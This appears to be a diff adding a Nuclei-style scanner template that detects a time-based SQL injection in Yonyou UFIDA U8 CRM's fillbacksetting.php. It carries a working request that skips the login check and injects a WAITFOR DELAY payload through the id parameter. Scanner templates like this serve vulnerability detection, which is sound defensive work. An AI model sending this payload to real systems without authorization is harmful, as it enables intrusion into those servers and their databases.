@@ -1,0 +1,28 @@
+id: yonyou-u8-crm-tb-sqli
+info:
+  name: UFIDA U8 CRM fillbacksetting.php - SQL Injection
+  severity: high
+  tags:
+  - yonyou
+  - u8-crm
+  - sqli
+  - vuln
+requests:
+- raw:
+  - '@timeout 20s
+
+    GET /config/fillbacksetting.php?DontCheckLogin=1&action=delete&id=-99;WAITFOR+DELAY+''0:0:6''-- HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Cookie: PHPSESSID=bgsesstimeout-;
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - duration>=6
+    - contains(body, "{\"success\":true}")
+    - status_code == 200
+    condition: and
